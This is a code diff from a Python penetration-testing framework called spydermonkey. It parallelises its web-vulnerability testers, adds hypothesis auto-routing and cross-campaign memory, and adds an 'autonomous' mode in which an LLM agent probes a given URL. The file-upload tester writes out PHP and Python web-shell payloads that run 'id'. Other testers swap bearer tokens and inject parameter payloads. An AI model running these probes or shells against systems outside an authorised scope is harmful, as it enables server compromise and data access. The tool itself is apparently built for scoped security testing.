+                    if hit:
+                        return [{"param": "Origin", "original": "baseline.probe.invalid",
                                  "payload": origin, "baseline": _gate_brief(b1),
-                                 "attack": _gate_brief(a), "url": u,
+                                 "attack": _gate_brief(a), "url": _u,
                                  "decisive": decisive, "reason": reason,
-                                 "stable": True})
+                                 "stable": True}]
+                    return []
+
+                jobs.append(("pool", job_cors))
                 continue
             if t["name"] in ("HARVEST", "DIRECTORY"):
                 # v5.5.0 — the path-probe differential: a guaranteed-missing
@@ -5810,17 +6803,23 @@ def cmd_testers(args):
                 if root in probed_roots:
                     continue
                 probed_roots.add(root)
-                ctrl = _http(root + "__spydermonkey_control__", timeout=timeout)
-                for path in t["paths"]:
-                    a = _http(root + path, timeout=timeout)
-                    hit, decisive, reason = _tester_verdict(t, path, ctrl, a)
-                    if hit:
-                        hits.append({"param": "path", "original": "(none)",
-                                     "payload": "/" + path,
-                                     "baseline": _gate_brief(ctrl),
-                                     "attack": _gate_brief(a), "url": root,
-                                     "decisive": decisive, "reason": reason,
-                                     "stable": True})
+
+                def job_paths(_t=t, _root=root):
+                    ctrl = _http(_root + "__spydermonkey_control__", timeout=timeout)
+                    out = []
+                    for path in _t["paths"]:
+                        a = _http(_root + path, timeout=timeout)
+                        hit, decisive, reason = _tester_verdict(_t, path, ctrl, a)
+                        if hit:
+                            out.append({"param": "path", "original": "(none)",
+                                        "payload": "/" + path,
+                                        "baseline": _gate_brief(ctrl),
+                                        "attack": _gate_brief(a), "url": _root,
+                                        "decisive": decisive, "reason": reason,
+                                        "stable": True})
+                    return out
+
+                jobs.append(("pool", job_paths))
                 continue
             if t["name"] == "FILEUPLOAD":
                 # v7.7.1 — the multipart special case: upload a php part that
@@ -5833,50 +6832,59 @@ def cmd_testers(args):
                     if f.get("field") and f.get("url") == u:
                         field = f["field"]
                         break
-                b1 = _http(u, timeout=timeout)
-                # v7.9.5 — the LANGUAGE-AMBIENT shells: the php twin includes
-                # the .php part, the python twin execs the .py part — either
-                # marker = the upload executes server-side
-                shells = (
-                    '<?php echo "SMRCE:" . shell_exec("id");?>',
-                    'import os; print("SMRCE:", os.getuid())',
-                )
-                boundary = "----SMUP"
-                parts = []
-                for fn, sh in (("sm.php", shells[0]), ("sm.py", shells[1])):
-                    parts.append(
-                        f"Content-Disposition: form-data; "
-                        f'name="{field}"; filename="{fn}"\r\n'
-                        f"Content-Type: application/x-php\r\n\r\n{sh}\r\n")
-                body = (f"--{boundary}\r\n" + f"--{boundary}\r\n".join(parts)
-                        + f"--{boundary}--\r\n").encode()
-                a = _http(u, "POST", data=body,
-                          headers={"Content-Type":
-                                   f"multipart/form-data; boundary={boundary}"},
-                          timeout=timeout)
-                hit, decisive, reason = _tester_verdict(t, "(upload)", b1, a)
-                if hit:
-                    hits.append({"param": field, "original": "(upload)",
+
+                def job_upload(_t=t, _u=u, _field=field):
+                    b1 = _http(_u, timeout=timeout)
+                    # v7.9.5 — the LANGUAGE-AMBIENT shells: the php twin includes
+                    # the .php part, the python twin execs the .py part — either
+                    # marker = the upload executes server-side
+                    shells = (
+                        '<?php echo "SMRCE:" . shell_exec("id");?>',
+                        'import os; print("SMRCE:", os.getuid())',
+                    )
+                    boundary = "----SMUP"
+                    parts = []
+                    for fn, sh in (("sm.php", shells[0]), ("sm.py", shells[1])):
+                        parts.append(
+                            f"Content-Disposition: form-data; "
+                            f'name="{_field}"; filename="{fn}"\r\n'
+                            f"Content-Type: application/x-php\r\n\r\n{sh}\r\n")
+                    body = (f"--{boundary}\r\n" + f"--{boundary}\r\n".join(parts)
+                            + f"--{boundary}--\r\n").encode()
+                    a = _http(_u, "POST", data=body,
+                              headers={"Content-Type":
+                                       f"multipart/form-data; boundary={boundary}"},
+                              timeout=timeout)
+                    hit, decisive, reason = _tester_verdict(_t, "(upload)", b1, a)
+                    if hit:
+                        return [{"param": _field, "original": "(upload)",
                                  "payload": "php shell (id)",
                                  "baseline": _gate_brief(b1),
-                                 "attack": _gate_brief(a), "url": u,
+                                 "attack": _gate_brief(a), "url": _u,
                                  "decisive": decisive, "reason": reason,
-                                 "stable": True})
+                                 "stable": True}]
+                    return []
+
+                jobs.append(("pool", job_upload))
                 continue
             if t["name"] == "REPLAY":
                 # v5.5.0 — the idempotency differential: the SAME logical
                 # request fired twice (N=2, validation-only). A countable
                 # effect that increments is the proof.
-                b1 = _http(u, timeout=timeout)
-                a = _http(u, timeout=timeout)
-                hit, decisive, reason = _tester_verdict(t, "(replay)", b1, a)
-                if hit:
-                    hits.append({"param": "replay", "original": "request #1",
+                def job_replay(_t=t, _u=u):
+                    b1 = _http(_u, timeout=timeout)
+                    a = _http(_u, timeout=timeout)
+                    hit, decisive, reason = _tester_verdict(_t, "(replay)", b1, a)
+                    if hit:
+                        return [{"param": "replay", "original": "request #1",
                                  "payload": "request #2 (identical)",
                                  "baseline": _gate_brief(b1),
-                                 "attack": _gate_brief(a), "url": u,
+                                 "attack": _gate_brief(a), "url": _u,
                                  "decisive": decisive, "reason": reason,
-                                 "stable": True})
+                                 "stable": True}]
+                    return []
+
+                jobs.append(("serial", job_replay))
                 continue
             for p in t["params"]:
                 if p not in params:
@@ -5890,55 +6898,134 @@ def cmd_testers(args):
                 if t["name"] == "AUTHZ" and p == t["params"][0]:
                     creds = [c for c in (ctx.get("credentials") or []) if ":" in c]
                     if len(creds) >= 2:
-                        hi, lo = creds[0], creds[1]
-                        h_tok, l_tok = hi.split(":", 1)[1], lo.split(":", 1)[1]
-                        hb = _http(base + "?" + urlencode(params), timeout=timeout,
-                                   headers={"Authorization": f"Bearer {h_tok}"})
-                        ha = _http(base + "?" + urlencode(params), timeout=timeout,
-                                   headers={"Authorization": f"Bearer {l_tok}"})
-                        hit = (ha["status"] == 200 and hb["status"] == 200
-                               and (hb["status"], hb["sha256"]) != (ha["status"], ha["sha256"]))
-                        if hit:
-                            hits.append({"param": f"auth({lo.split(':')[0]})",
+                        def job_authz(_t=t, _u=u, _base=base, _params=params,
+                                      _creds=creds):
+                            hi, lo = _creds[0], _creds[1]
+                            h_tok, l_tok = hi.split(":", 1)[1], lo.split(":", 1)[1]
+                            hb = _http(_base + "?" + urlencode(_params), timeout=timeout,
+                                       headers={"Authorization": f"Bearer {h_tok}"})
+                            ha = _http(_base + "?" + urlencode(_params), timeout=timeout,
+                                       headers={"Authorization": f"Bearer {l_tok}"})
+                            hit = (ha["status"] == 200 and hb["status"] == 200
+                                   and (hb["status"], hb["sha256"]) != (ha["status"], ha["sha256"]))
+                            if hit:
+                                return [{"param": f"auth({lo.split(':')[0]})",
                                          "original": f"Bearer {h_tok[:12]}…",
                                          "payload": f"Bearer {l_tok[:12]}…",
                                          "baseline": _gate_brief(hb),
-                                         "attack": _gate_brief(ha), "url": u,
+                                         "attack": _gate_brief(ha), "url": _u,
                                          "decisive": True,
                                          "reason": "low-priv credential received a "
                                                    "different 200 body on the same route",
-                                         "stable": True})
+                                         "stable": True}]
+                            return []
+
+                        jobs.append(("pool", job_authz))
                         continue
                 for atk in t["attacks"](orig):
-                    b1 = _http(base + "?" + urlencode({**params, p: orig}), timeout=timeout)
-                    b2 = _http(base + "?" + urlencode({**params, p: orig}), timeout=timeout)
-                    a = _http(base + "?" + urlencode({**params, p: atk}), timeout=timeout)
-                    hit, decisive, reason = _tester_verdict(t, atk, b1, a)
-                    stable = (b1["status"], b1["sha256"]) == (b2["status"], b2["sha256"])
-                    if not stable:
-                        decisive, reason = False, "unstable baseline across control repeats"
-                    elif not hit and t["name"] in ("SSRF", "REDIRECT"):
-                        # a redirect-class finding can live in the Location header
-                        # alone (302 with a swapped target) — body-diff misses it
-                        bl = (b1.get("headers") or {}).get("location", "")
-                        al = (a.get("headers") or {}).get("location", "")
-                        if bl and al and bl != al:
-                            hit, decisive, reason = True, True, \
-                                f"302 Location swapped: {bl[:30]} → {al[:40]}"
-                    if hit:
-                        hits.append({"param": p, "original": orig, "payload": atk,
-                                     "baseline": _gate_brief(b1),
-                                     "attack": _gate_brief(a), "url": u,
-                                     "decisive": decisive, "reason": reason,
-                                     "stable": stable})
-        results[t["name"]] = hits
+                    raws = ((False, True)
+                            if t["name"] in _RAW_EVIDENCE
+                            and any(ch in atk for ch in "{}<>$") else (False,))
+                    for raw in raws:
+                        def job_param(_t=t, _u=u, _base=base, _params=params,
+                                      _p=p, _orig=orig, _atk=atk, _raw=raw):
+                            def fetch(val):
+                                q = {**_params, _p: val}
+                                if not _raw:
+                                    return _http(_base + "?" + urlencode(q),
+                                                 timeout=timeout)
+                                from urllib.parse import quote_plus
+                                return _http(_base + "?" + "&".join(
+                                    f"{k}={v}" if k == _p
+                                    else f"{k}={quote_plus(str(v))}"
+                                    for k, v in q.items()), timeout=timeout)
 
-    threads = [threading.Thread(target=run_tester, args=(t,), daemon=True)
-               for t in TESTERS]
-    for th in threads:
-        th.start()
-    for th in threads:
-        th.join()
+                            def loc(d):
+                                return (d.get("headers") or {}).get("location", "")
+
+                            b1 = fetch(_orig)
+                            b2 = fetch(_orig)
+                            a1 = fetch(_atk)
+                            stable = ((b1["status"], b1["sha256"])
+                                      == (b2["status"], b2["sha256"]))
+                            hit, decisive, reason = _tester_verdict(
+                                _t, _atk, b1, a1)
+                            if not hit and _t["name"] in ("SSRF", "REDIRECT"):
+                                # a redirect-class finding can live in the Location
+                                # header alone (302 with a swapped target)
+                                bl, al = loc(b1), loc(a1)
+                                if bl and al and bl != al:
+                                    hit, decisive, reason = True, True, \
+                                        f"302 Location swapped: {bl[:30]} → {al[:40]}"
+                            pair = (_orig, _atk, b1, a1)
+                            # v8.3 Phase 3 — THE DIFFERENTIAL IS SYMMETRIC: the two
+                            # values of one param are just a controlled comparison;
+                            # which one is called "baseline" is arbitrary. When the
+                            # forward direction is not decisive, retry with the
+                            # values swapped (the attack value must itself be a
+                            # stable control) before downgrading to a hypothesis.
+                            if stable and hit and not decisive \
+                                    and _t["name"] in _REVERSE_EVIDENCE:
+                                a2 = fetch(_atk)
+                                if ((a1["status"], a1["sha256"])
+                                        == (a2["status"], a2["sha256"])):
+                                    rhit, rdec, rreason = _tester_verdict(
+                                        _t, _orig, a1, b1)
+                                    if not rhit and _t["name"] in ("SSRF",
+                                                                  "REDIRECT"):
+                                        rbl, ral = loc(a1), loc(b1)
+                                        if rbl and ral and rbl != ral:
+                                            rhit, rdec, rreason = True, True, \
+                                                f"302 Location swapped: {rbl[:30]} → {ral[:40]}"
+                                    if rdec:
+                                        pair = (_atk, _orig, a1, b1)
+                                        decisive, reason = rdec, rreason
+                            if not stable:
+                                decisive, reason = False, \
+                                    "unstable baseline across control repeats"
+                            if hit:
+                                _o, _pl, _b, _a = pair
+                                return [{"param": _p, "original": _o,
+                                         "payload": _pl,
+                                         "baseline": _gate_brief(_b),
+                                         "attack": _gate_brief(_a), "url": _u,
+                                         "decisive": decisive,
+                                         "reason": reason + (" (raw marker)"
+                                                             if _raw else ""),
+                                         "stable": stable}]
+                            return []
+
+                        jobs.append(("pool", job_param))
+        return jobs
+
+    # Build every tester's probe jobs up front, then dispatch them through ONE
+    # shared bounded pool: the cap is on in-flight HTTP probe sequences, not on
+    # testers, so a lone straggler never serializes the whole sweep. REPLAY and
+    # MASSASSIGN (repeat-state / state-changing POSTs) run strictly serial.
+    all_hits: dict[str, list] = {t["name"]: [] for t in TESTERS}
+    pool_jobs, serial_jobs = [], []
+    for t in TESTERS:
+        for kind, job in _build_jobs(t):
+            (serial_jobs if kind == "serial" else pool_jobs).append((t["name"], job))
+
+    def _run_job(job):
+        try:
+            return job() or []
+        except Exception:
+            return []
+
+    if concurrency <= 1:
+        ordered = [(n, _run_job(j)) for n, j in pool_jobs]
+        ordered += [(n, _run_job(j)) for n, j in serial_jobs]
+    else:
+        import concurrent.futures
+        with concurrent.futures.ThreadPoolExecutor(max_workers=concurrency) as pool:
+            futs = [(n, pool.submit(_run_job, j)) for n, j in pool_jobs]
+            ordered = [(n, f.result()) for n, f in futs]
+        ordered += [(n, _run_job(j)) for n, j in serial_jobs]
+    for name, out in ordered:
+        all_hits[name].extend(out)
+    results = {t["name"]: all_hits[t["name"]] for t in TESTERS}
     produced = confirmed = hypotheses = total = 0
     out_rows = []
     for t in TESTERS:
@@ -6044,11 +7131,41 @@ def cmd_hypothesis(args):
     """THE REASONING ENGINE — the family's datasets → ranked, wall-checked
     hypothesis cards that guide ANY model toward unconfirmed vulnerability
     instances. Generation is offline reasoning (no live fire); every card's
-    execution still goes through the same scope authority and 3-gate engine."""
+    execution still goes through the same scope authority and 3-gate engine.
+
+    v8.3 Phase 2: MNEMOSYNE auto-boost + negative-result priors are folded
+    into ranking automatically, and every card is annotated with its route
+    (`auto_executable` + `route` argv) so the kernel can route it to the
+    matching probe without a model turn."""
     import hypothesis as hy
     camp = _camp(args.target)
     _ensure_campaign(args.target, url=getattr(args, "url", None))
     state = hy.load_state(camp)
+    # current-campaign disproofs are first-class negative priors even before
+    # the next `mnemosyne build` indexes the events file
+    prev = _load_json(camp / "hypothesis-state.json", {"cards": []})
+    local_negs = []
+    for p in prev.get("cards", []):
+        if p.get("status") == "disproven":
+            probe = p.get("probe") or {}
+            local_negs.append({
+                "cls": p.get("cls"), "asset": p.get("asset"),
+                "method": f"{p.get('kind', '')}:{probe.get('param', '')}",
+                "reason": (p.get("title") or "disproven")[:160],
+                "created": p.get("at") or _now(), "target": args.target,
+            })
+    confirmed_tested = sorted({str(r.get("cls", "")).upper()
+                               for r in (state.get("ledger") or [])
+                               if str(r.get("status", "")).upper() == "CONFIRMED"})
+    mem = _mnemosyne_profile(args.target, state.get("context"),
+                             tested_classes=confirmed_tested,
+                             confirmed_classes=confirmed_tested)
+    if local_negs:
+        mem = dict(mem)
+        mem["negative_results"] = local_negs + list(
+            mem.get("negative_results") or [])
+    state["memory"] = mem
+
     kinds = tuple(k.strip() for k in (args.kinds or
                  "surface,cve-map,variant,chain").split(",") if k.strip())
     out = hy.generate(state, args.target, url=getattr(args, "url", None),
@@ -6058,6 +7175,7 @@ def cmd_hypothesis(args):
     # the wall, in code: a card whose asset is a URL must pass the scope gate
     # or it is marked scope-blocked (execution would refuse anyway — marking
     # it here keeps the model from wasting a turn on it)
+    hyp_ledger = state.get("ledger") or _ledger_load(args.target)
     for c in cards:
         asset = c.get("asset") or ""
         if asset.startswith(("http://", "https://")):
@@ -6066,12 +7184,28 @@ def cmd_hypothesis(args):
             c["scope"] = "ok" if ok else "blocked"
         else:
             c["scope"] = "ok"
+        # auto-route metadata: which probe executes this card?
+        try:
+            b, atks = _hypothesis_request_pair(c, hyp_ledger)
+        except Exception:
+            b, atks = None, []
+        auto = bool(b and atks and c.get("scope") != "blocked")
+        c["auto_executable"] = auto
+        if auto:
+            c["route"] = ["hypothesis", "run", "--target", args.target,
+                          "--id", c["id"]]
+        elif c.get("scope") == "blocked":
+            c["route"] = None
+        elif isinstance(asset, str) and asset.startswith(("http://", "https://")):
+            c["route"] = ["testers", "--target", args.target, "--url", asset]
+        else:
+            c["route"] = ["hypothesis", "brief", "--target", args.target]
     blocked = sum(1 for c in cards if c.get("scope") == "blocked")
+    auto_count = sum(1 for c in cards if c.get("auto_executable"))
 
     # persist the generation + mark what is new since the last one; a card
     # already FIRED keeps its verdict/status across regeneration (regenerating
     # must never make the engine re-fire the same hypothesis)
-    prev = _load_json(camp / "hypothesis-state.json", {"cards": []})
     prev_by_key = {(p.get("kind"), p.get("cls"), p.get("asset"), p.get("title")):
                    p for p in prev.get("cards", [])}
     seen = {(p.get("cls"), p.get("asset"), p.get("kind"))
@@ -6084,12 +7218,18 @@ def cmd_hypothesis(args):
             c["fired"] = old.get("fired")
             c["at"] = old.get("at")
     fresh = [c for c in cards if (c["cls"], c.get("asset"), c["kind"]) not in seen]
+    next_card = next((c for c in cards
+                      if c.get("auto_executable") and not c.get("status")),
+                     None)
+    next_route = (["hypothesis", "run", "--target", args.target,
+                   "--id", next_card["id"]] if next_card else None)
     _atomic_write(camp / "hypothesis-state.json",
                   json.dumps({"generated": _now(), "target": args.target,
                               "kinds": list(kinds), "cards": cards[:200]},
                              indent=2))
     _event(args.target, "hypothesis",
-           f"generated {len(cards)} cards ({len(fresh)} new · {blocked} scope-blocked)")
+           f"generated {len(cards)} cards ({len(fresh)} new · {blocked} scope-blocked"
+           f" · {auto_count} auto-routable)")
 
     if args.action == "brief":
         brief = out["brief"]
@@ -6106,8 +7246,9 @@ def cmd_hypothesis(args):
         print()
         for c in brief["hypotheses"]:
             mark = "✓" if c.get("scope") == "ok" else "⛔"
+            auto = "auto" if c.get("auto_executable") else "manual"
             print(f"  {mark} {c['id']} [{c['kind']:7s}] {c['cls']:10s} "
-                  f"score={c['score']:.2f}  {c['title'][:70]}")
+                  f"score={c['score']:.2f} [{auto}]  {c['title'][:70]}")
             for w in c["why"]:
                 print(f"      why: {w}")
             probe = c.get("probe") or {}
@@ -6118,23 +7259,34 @@ def cmd_hypothesis(args):
                 print(f"      probe payloads: {probe['payloads'][:3]}")
             elif probe.get("paths"):
                 print(f"      probe paths: {probe['paths']}")
+            if c.get("route"):
+                print(f"      route: spydermonkey {' '.join(c['route'])}")
             if c.get("citations"):
                 print(f"      citations: {', '.join(c['citations'])}")
         return 0
 
     payload = {"target": args.target, "kinds": list(kinds), "total": len(cards),
                "new": len(fresh), "scope_blocked": blocked,
+               "auto_executable": auto_count,
+               "memory_boosted": sum(1 for c in cards if c.get("memory_boost")),
+               "cooccurrence_boosted": sum(1 for c in cards
+                                           if c.get("cooccurrence_boost")),
+               "negative_deprioritized": sum(1 for c in cards
+                                             if c.get("negative_prior")),
+               "next_route": next_route,
                "cards": cards, "brief": out["brief"]}
     if _json_mode(args):
         _emit(args, payload)
         return 0
     print(f"═══ SPYDERMONKEY HYPOTHESIS ENGINE — {len(cards)} card(s) "
-          f"({len(fresh)} new · {blocked} scope-blocked) ═══")
+          f"({len(fresh)} new · {blocked} scope-blocked · {auto_count} auto-routable) ═══")
     for c in cards[:24]:
         mark = "✓" if c.get("scope") == "ok" else "⛔"
         print(f"  {mark} {c['id']} [{c['kind']:7s}] {c['cls']:10s} "
               f"score={c['score']:.2f}  {c['title'][:72]}")
         print(f"      why: {'; '.join(c['why'][:2])}")
+        if c.get("route"):
+            print(f"      route: spydermonkey {' '.join(c['route'])}")
     if len(cards) > 24:
         print(f"  … {len(cards) - 24} more (—json for all · hypothesis brief for the model document)")
     return 0
@@ -6269,6 +7421,48 @@ def _hypothesis_request_pair(card: dict, ledger: list) -> tuple:
         attacks = [(p, {"method": method, "url": b + "/" + str(p).lstrip("/")})
                    for p in probe["paths"]]
         return base, attacks
+
+    if card.get("kind") == "cve-map" and probe.get("params") and probe.get("payloads"):
+        # v8.3 auto-routing: param-style CVE families (express/qs operator
+        # injection, template evaluation, JWT alg:none, ...) adapt onto a
+        # ledger asset that carries one of the probe's params (or the first
+        # in-scope http asset when no param matches).
+        wanted = {str(p).lower() for p in probe["params"]}
+        asset = ""
+        fallback = ""
+        for r in ledger:
+            a = r.get("asset") or ""
+            if not a.startswith(("http://", "https://")):
+                continue
+            if not fallback:
+                fallback = a
+            pairs_r = parse_qsl(urlsplit(a).query, keep_blank_values=True)
+            if any(k.lower() in wanted for k, _ in pairs_r):
+                asset = a
+                break
+        asset = asset or fallback
+        if not asset:
+            return None, []
+        sp = urlsplit(asset)
+        pairs = parse_qsl(sp.query, keep_blank_values=True)
+        base = urlunsplit((sp.scheme, sp.netloc, sp.path, "", ""))
+        if pairs:
+            p0 = next((k for k, _ in pairs if k.lower() in wanted), pairs[0][0])
+            orig = dict(pairs)
+            base_q = urlencode(orig)
+            out = []
+            for atk in probe["payloads"]:
+                q = dict(orig)
+                q[p0] = atk
+                out.append((atk, {"method": "GET",
+                                  "url": base + "?" + urlencode(q)}))
+            return {"method": "GET",
+                    "url": base + ("?" + base_q if base_q else "")}, out
+        p0 = str(probe["params"][0])
+        out = [(atk, {"method": "GET",
+                      "url": base + "?" + urlencode({p0: atk})})
+               for atk in probe["payloads"]]
+        return {"method": "GET", "url": base}, out
 
     if card.get("kind") == "cve-map" and probe.get("paths"):
         # cve-map card: derive the origin from the ledger's first in-scope http
@@ -6438,6 +7632,24 @@ def cmd_hypothesis_run(args):
                                  force_hypothesis=True)
         finding_id = e.get("id")
         verdict = "hypothesis"
+
+    # feed MNEMOSYNE: a disproof is a first-class negative result (indexed by
+    # `mnemosyne build` from events.jsonl and applied immediately by the next
+    # `hypothesis gen` as a negative prior for this asset+class)
+    _ev_cls = card.get("cls")
+    _ev_method = (f"{card.get('kind', '')}:"
+                  f"{(card.get('probe') or {}).get('param', '')}")
+    if verdict == "disproven":
+        _event(args.target, "hypothesis.negative",
+               f"{card['id']} {card.get('title', '')[:120]}",
+               cls=_ev_cls, method=_ev_method,
+               asset=card.get("asset", ""),
+               reason="responses identical on every attack")
+    else:
+        _event(args.target, f"hypothesis.{verdict}",
+               f"{card['id']} {card.get('title', '')[:120]}",
+               cls=_ev_cls, method=_ev_method,
+               asset=card.get("asset", ""), finding=finding_id)
 
     # persist the card's outcome — the regeneration loop reads this
     for c in cards:
@@ -6814,7 +8026,7 @@ def cmd_mission(args):
     if plan_only:
         fleet_plan = []
         if not args.skip_fleet:
-            rc, out, err = _run([sys.executable, str(Path(__file__).resolve())]
+            out, err, rc = _run([sys.executable, str(Path(__file__).resolve())]
                                 + fleet_argv + ["--dry-run", "--json"], timeout=30)
             try:
                 fleet_plan = json.loads(out).get("plan", [])
@@ -7110,7 +8322,7 @@ def _run_selftest(quick: bool = False) -> dict:
         if not quick:
             json_run("testers demo",
                      ["testers", "--target", "selftest", "--demo"],
-                     lambda p: len(p.get("testers", [])) == 18 and p.get("confirmed", 0) >= 1,
+                     lambda p: len(p.get("testers", [])) >= 18 and p.get("confirmed", 0) >= 1,
                      timeout=90)
             json_run("chain detect",
                      ["chain", "detect", "--target", "selftest"],
@@ -7302,6 +8514,8 @@ def _build_parser() -> argparse.ArgumentParser:
     nx.add_argument("--url")
     nx.add_argument("--domain")
     nx.add_argument("--json", action="store_true", help="machine-readable directive")
+    nx.add_argument("--autonomous", action="store_true",
+                    help="autonomous mode: auto-generate scope, run plan→execute→absorb")
     ab = sub.add_parser("absorb", help="KERNEL: validate a result through the gates, ingest, re-plan")
     ab.add_argument("--target", required=True)
     ab.add_argument("--file", required=True, help="result JSON (schema: next --json)")
@@ -7324,6 +8538,15 @@ def _build_parser() -> argparse.ArgumentParser:
     ms.add_argument("--dry-run", action="store_true", help="alias for --plan")
     ms.add_argument("--resume", action="store_true", help="skip completed mission steps")
     ms.add_argument("--timeout", type=int, default=300)
+    
+    # v8.6: AUTONOMOUS — one command, zero friction. Point it at a URL and it runs.
+    au = sub.add_parser("autonomous", help="AUTONOMOUS MODE: one command, zero friction. Just point it at a URL.")
+    au.add_argument("--target", required=True, help="campaign target name")
+    au.add_argument("--url", required=True, help="the URL to test")
+    au.add_argument("--domain")
+    au.add_argument("--steps", type=int, default=20, help="max autonomous steps (default: 20)")
+    au.add_argument("--timeout", type=int, default=120, help="per-step timeout in seconds")
+    au.add_argument("--no-agent", action="store_true", help="use autopilot (no LLM agent)")
 
     ph = sub.add_parser("phases", help="the 13-phase methodology board")
     ph.add_argument("--target", required=True)
@@ -7434,6 +8657,10 @@ def _build_parser() -> argparse.ArgumentParser:
     cw.add_argument("--url", required=True)
     cw.add_argument("--depth", type=int, default=2)
     cw.add_argument("--timeout", type=int, default=8)
+    dr = sub.add_parser("drift", help="SURFACE DRIFT: endpoint/param/post-form changes across crawl snapshots")
+    dr.add_argument("--target", required=True)
+    dr.add_argument("--limit", type=int, default=20)
+    dr.add_argument("--json", action="store_true")
     tk = sub.add_parser("takeover", help="THE TAKEOVER ENGINE: dangling CNAME fingerprints (read-only, NO-GAIN)")
     tk.add_argument("--target", required=True)
     tk.add_argument("--domain", required=True)
@@ -7465,6 +8692,15 @@ def _build_parser() -> argparse.ArgumentParser:
     mm.add_argument("--target", required=True)
     mm.add_argument("--forget", action="store_true")
     mm.add_argument("--json", action="store_true")
+    # ── v8.3.0: MNEMOSYNE cross-campaign memory engine ──────────────────────
+    mn = sub.add_parser("mnemosyne", help="MNEMOSYNE (v1.0): cross-campaign memory — build index, query by archetype, memory boost, decay report")
+    mn.add_argument("action", choices=("build", "query", "report", "decay"))
+    mn.add_argument("--target", help="query: target name for report action")
+    mn.add_argument("--archetypes", help="query: comma-separated target archetypes (serverless,microservices,graphql)")
+    mn.add_argument("--classes", help="query: comma-separated classes to filter")
+    mn.add_argument("--min-confidence", dest="min_confidence", type=float, default=0.0)
+    mn.add_argument("--dry-run", action="store_true")
+    mn.add_argument("--json", action="store_true")
     rm = sub.add_parser("remediate", help="THE FIX LOOP: recipe + machine-checked re-proof (lab walls)")
     rm.add_argument("--target", required=True)
     rm.add_argument("--id", dest="id", required=True)
@@ -7487,13 +8723,15 @@ def _build_parser() -> argparse.ArgumentParser:
     wt.add_argument("--json", action="store_true")
     sv.add_argument("--port", type=int, default=9644)
 
-    ts = sub.add_parser("testers", help="18 parallel sub-testers over the session context")
+    ts = sub.add_parser("testers", help="20 parallel sub-testers over the session context")
     ts.add_argument("--target", required=True)
     ts.add_argument("--url", action="append",
                     help="baseline target url (repeatable: one entry per surface)")
     ts.add_argument("--demo", action="store_true",
                     help="strike the built-in lab replica (no setup)")
     ts.add_argument("--timeout", type=int, default=8)
+    ts.add_argument("--concurrency", type=int, default=16,
+                    help="max concurrent http probe sequences (default: 16, max: 64)")
 
     cv = sub.add_parser("coverage", help="phase × deliverable matrix + gaps")
     cv.add_argument("--target", required=True)
@@ -7514,7 +8752,12 @@ def _build_parser() -> argparse.ArgumentParser:
 
     st = sub.add_parser("status", help="family meta-status")
     st.add_argument("--target")
-    st.add_argument("--fast", action="store_true", help="presence only; do not run engine verify")
+    stg = st.add_mutually_exclusive_group()
+    stg.add_argument("--fast", action="store_true",
+                     help="presence only; do not run engine checks")
+    stg.add_argument("--fast-live", dest="fast_live", action="store_true",
+                     help="liveness check: each engine's --help smoke (fast; "
+                          "full verify stays in verify/status)")
 
     vf = sub.add_parser("verify", help="meta self-check + live gate proof + selftest")
     vf.add_argument("--fast", action="store_true", help="presence-only engine checks")
@@ -7579,6 +8822,8 @@ def _build_parser() -> argparse.ArgumentParser:
 
     doc = sub.add_parser("doctor", help="full health check: engines · scope · states · canon · ledger")
     doc.add_argument("--fast", action="store_true")
+    doc.add_argument("--refresh", action="store_true",
+                    help="bypass the incremental campaign cache and re-check every campaign")
     doc.add_argument("--fix", action="store_true",
                     help="tighten scope perms; rename corrupt JSON; remove stale temp files")
 
@@ -7625,6 +8870,137 @@ def _build_parser() -> argparse.ArgumentParser:
     fl.add_argument("--timeout", type=int, default=45)
     fl.add_argument("--retries", type=int, default=0)
 
+    # v8.4 — autonomous improvement modules
+    chs = sub.add_parser("chain-synthesize", help="AUTO CHAIN SYNTHESIS: cooccurrence → candidate chains (writes to synthesized-chains.jsonl)")
+    chs.add_argument("--home", default=Path.home() / ".redteam")
+    chs.add_argument("--top", type=int, default=10)
+    chs.add_argument("--json", action="store_true")
+    chs.add_argument("--append", action="store_true")
+    
+    eor = sub.add_parser("error-oracle", help="ERROR-DIFFERENTIAL ORACLE: detect HTTP error-based info leakage")
+    eo_sub = eor.add_subparsers(dest="eor_cmd", required=True)
+    eo_scan = eo_sub.add_parser("scan", help="scan for oracle patterns")
+    eo_scan.add_argument("--url", required=True)
+    eo_scan.add_argument("--baseline", help="baseline response JSON")
+    eo_scan.add_argument("--attack", help="attack response JSON")
+    eo_scan.add_argument("--json", action="store_true")
+    eo_analyze = eo_sub.add_parser("analyze", help="analyze existing results")
+    eo_analyze.add_argument("--results", required=True)
+    
+    nbg = sub.add_parser("noise-budget", help="NOISE BUDGET: track/prohibit request blast radius per engagement")
+    nb_sub = nbg.add_subparsers(dest="nb_cmd", required=True)
+    nb_status = nb_sub.add_parser("status", help="show budget status")
+    nb_status.add_argument("--target", required=True)
+    nb_consume = nb_sub.add_parser("consume", help="consume budget")
+    nb_consume.add_argument("--target", required=True)
+    nb_consume.add_argument("--requests", type=int, required=True)
+    nb_consume.add_argument("--endpoint", default="")
+    
+    ss_mod = sub.add_parser("session-state", help="PERSISTENT SESSION STATE: cross-session done_ids tracking")
+    ss_sub = ss_mod.add_subparsers(dest="ss_cmd", required=True)
+    ss_load = ss_sub.add_parser("load", help="load state")
+    ss_load.add_argument("--target", required=True)
+    ss_mark = ss_sub.add_parser("mark", help="mark directive done")
+    ss_mark.add_argument("--target", required=True)
+    ss_mark.add_argument("--directive", required=True)
+    ss_class = ss_sub.add_parser("class-done", help="mark class pruned")
+    ss_class.add_argument("--target", required=True)
+    ss_class.add_argument("--class", required=True, dest="cls")
+    ss_class.add_argument("--attempts", type=int, default=0)
+    ss_class.add_argument("--pruned", action="store_true")
+    
+    neg = sub.add_parser("negative-propagate", help="CROSS-CAMPAIGN NEGATIVES: build/check/propagate proven-negatives")
+    neg.add_argument("action", choices=("build", "check", "propagate"))
+    neg.add_argument("--home", default=Path.home() / ".redteam")
+    neg.add_argument("--class", dest="cls", default="")
+    neg.add_argument("--probe", default="")
+    neg.add_argument("--endpoint", default="")
+    neg.add_argument("--note", default="")
+    neg.add_argument("--campaign", default="unknown")
+    
+    cpi = sub.add_parser("corpus-index", help="CORPUS SEARCH: BM25 semantic search over skill files")
+    cp_sub = cpi.add_subparsers(dest="cp_cmd", required=True)
+    cp_build = cp_sub.add_parser("build", help="build the index")
+    cp_build.add_argument("--home", default=Path.home() / ".redteam")
+    cp_build.add_argument("--corpora", nargs="*", help="extra corpus dirs")
+    cp_query = cp_sub.add_parser("query", help="search the corpus")
+    cp_query.add_argument("--home", default=Path.home() / ".redteam")
+    cp_query.add_argument("--goal", required=True)
